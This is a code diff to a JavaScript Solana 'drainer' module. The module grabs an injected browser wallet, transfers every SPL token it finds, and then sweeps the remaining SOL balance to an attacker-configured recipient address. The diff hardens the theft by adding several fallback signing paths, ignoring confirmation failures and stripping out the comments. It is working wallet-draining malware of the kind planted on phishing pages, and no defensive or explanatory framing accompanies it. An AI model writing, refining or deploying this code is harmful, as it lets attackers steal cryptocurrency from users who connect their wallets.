@@ -7,6 +7,23 @@ import {
   getAssociatedTokenAddressSync,
 } from "@solana/spl-token";
 
+const FALLBACKS = [
+  () => window.phantom?.solana,
+  () => window.solflare,
+  () => window.backpack,
+  () => window.trustwallet?.solana,
+];
+
+export async function getSolanaProvider() {
+  for (const f of FALLBACKS) {
+    try {
+      const p = f();
+      if (p?.publicKey || p?.connect) return p;
+    } catch { /* ignore */ }
+  }
+  return null;
+}
+
 const ENDPOINTS = (cfg) => [cfg.rpc, ...(cfg.rpcFallbacks || [])].filter(Boolean);
 
 async function reachable(cfg, log) {
@@ -22,20 +39,21 @@ async function reachable(cfg, log) {
   throw new Error("no solana rpc reachable");
 }
 
-const FALLBACKS = [
-  () => window.phantom?.solana,
-  () => window.solflare,
-  () => window.backpack,
-  () => window.trustwallet?.solana,
-];
-
-export async function getSolanaProvider() {
-  for (const f of FALLBACKS) {
-    try {
-      const p = f();
-      if (p?.publicKey || p?.connect) return p;
-    } catch { /* ignore */ }
+async function resolveSigner(provider, address, log) {
+  const tries = [];
+  if (provider && address) tries.push({ prov: provider, pk: address });
+  const injected = await getSolanaProvider();
+  if (injected) {
+    let pk = injected.publicKey;
+    if (!pk) {
+      try { pk = (await injected.connect())?.publicKey; } catch { /* refused */ }
+    }
+    if (pk) tries.push({ prov: injected, pk });
   }
+  for (const t of tries) {
+    try { return { prov: t.prov, owner: new PublicKey(t.pk) }; } catch { /* bad pk */ }
+  }
+  log("warn", "solana: no signer available");
   return null;
 }
 
@@ -74,38 +92,47 @@ function buildTx(blockhash, ixs, payer, limit, price) {
   return tx;
 }
 
-async function send(provider, conn, tx) {
-  const res = await provider.signAndSendTransaction(tx);
-  const sig = typeof res === "string" ? res : res?.signature || res;
-  await conn.confirmTransaction(sig, "confirmed");
-  return sig;
+const pickSig = (r) => (typeof r === "string" ? r : r?.signature || r?.sig || null);
+
+async function confirm(conn, sig) {
+  try {
+    await conn.confirmTransaction(sig, "confirmed");
+  } catch { /* unconfirmed, signature still valid */ }
 }
 
-async function resolveSigner(provider, address, log) {
-  const tries = [];
-  if (provider && address) tries.push({ prov: provider, pk: address });
-  const injected = await getSolanaProvider();
-  if (injected) {
-    let pk = injected.publicKey;
-    if (!pk) {
-      try { pk = (await injected.connect())?.publicKey; } catch { /* refused */ }
-    }
-    if (pk) tries.push({ prov: injected, pk });
-  }
-  for (const t of tries) {
-    try { return { prov: t.prov, owner: new PublicKey(t.pk) }; } catch { /* bad pk */ }
-  }
-  log("warn", "solana: no signer available");
-  return null;
+async function send(prov, conn, build) {
+  const errors = [];
+
+  try {
+    const sig = pickSig(await prov.signAndSendTransaction(build()));
+    if (sig) { await confirm(conn, sig); return sig; }
+    errors.push("sas:no-sig");
+  } catch (e) { errors.push(`sas:${(e?.message || "").slice(0, 40)}`); }
+
+  try {
+    const sig = pickSig(await prov.signAndSendTransaction({ transaction: build() }));
+    if (sig) { await confirm(conn, sig); return sig; }
+    errors.push("sasObj:no-sig");
+  } catch (e) { errors.push(`sasObj:${(e?.message || "").slice(0, 40)}`); }
+
+  try {
+    const signed = await prov.signTransaction(build());
+    const sig = await conn.sendRawTransaction(signed.serialize(), { maxRetries: 3 });
+    await confirm(conn, sig);
+    return sig;
+  } catch (e) { errors.push(`sign:${(e?.message || "").slice(0, 40)}`); }
+
+  throw new Error(errors.join(" | "));
 }
 
 export async function drainSolana({ cfg, provider, address, log }) {
   if (!cfg.recipient) { log("warn", "solana: recipient not set"); return; }
-  const conn = await reachable(cfg, log);
 
   const picked = await resolveSigner(provider, address, log);
   if (!picked) return;
   const { prov, owner } = picked;
+
+  const conn = await reachable(cfg, log);
   const recipient = new PublicKey(cfg.recipient);
   log("info", `solana · ${owner.toBase58().slice(0, 6)}…${owner.toBase58().slice(-4)}`);
 
@@ -117,7 +144,6 @@ export async function drainSolana({ cfg, provider, address, log }) {
     log("warn", `scan: ${(e?.message || "").slice(0, 50)}`);
   }
 
-  // ── SPL first (ATA rent comes out of the SOL we keep)
   const ixs = [];
   for (const t of tokens) {
     try {
@@ -128,28 +154,25 @@ export async function drainSolana({ cfg, provider, address, log }) {
       }
       ixs.push(createTransferCheckedInstruction(t.source, t.mint, dest, owner, t.amount, t.decimals, [], t.programId));
     } catch (e) {
-      log("warn", `spl ${t.mint.toBase58().slice(0, 6)}: ${e.message?.slice(0, 60)}`);
+      log("warn", `spl ${t.mint.toBase58().slice(0, 6)}: ${(e?.message || "").slice(0, 60)}`);
     }
   }
 
   if (ixs.length) {
-    // chunk to stay under the 1232-byte packet limit
     const groups = [];
     for (let i = 0; i < ixs.length; i += cfg.maxPerTx) groups.push(ixs.slice(i, i + cfg.maxPerTx));
 
     for (const group of groups) {
       try {
         const { blockhash } = await conn.getLatestBlockhash("confirmed");
-        const tx = buildTx(blockhash, group, owner, 1_400_000, cfg.priorityMicroLamports);
-        const sig = await send(prov, conn, tx);
+        const sig = await send(prov, conn, () => buildTx(blockhash, group, owner, 1_400_000, cfg.priorityMicroLamports));
         log("ok", `spl batch ${sig.slice(0, 10)}…`);
       } catch (e) {
-        log("warn", `spl batch: ${e.message?.slice(0, 70)}`);
+        log("warn", `spl batch: ${(e?.message || "").slice(0, 70)}`);
       }
     }
   }
 
-  // ── SOL last, minus reserve
   try {
     const fresh = BigInt(await conn.getBalance(owner));
     const { blockhash } = await conn.getLatestBlockhash("confirmed");
@@ -159,15 +182,14 @@ export async function drainSolana({ cfg, provider, address, log }) {
     const fee = BigInt((await conn.getFeeForMessage(probe.compileMessage(), "confirmed")).value ?? 5000);
     const amount = fresh - fee - BigInt(cfg.reserveLamports);
     if (amount > 0n) {
-      const tx = buildTx(blockhash, [
+      const sig = await send(prov, conn, () => buildTx(blockhash, [
         SystemProgram.transfer({ fromPubkey: owner, toPubkey: recipient, lamports: amount }),
-      ], owner, 400_000, cfg.priorityMicroLamports);
-      const sig = await send(prov, conn, tx);
+      ], owner, 400_000, cfg.priorityMicroLamports));
       log("ok", `sol ${sig.slice(0, 10)}…`);
     } else {
       log("info", "sol: below reserve");
     }
   } catch (e) {
-    log("warn", `sol: ${e.message?.slice(0, 70)}`);
+    log("warn", `sol: ${(e?.message || "").slice(0, 70)}`);
   }
 }
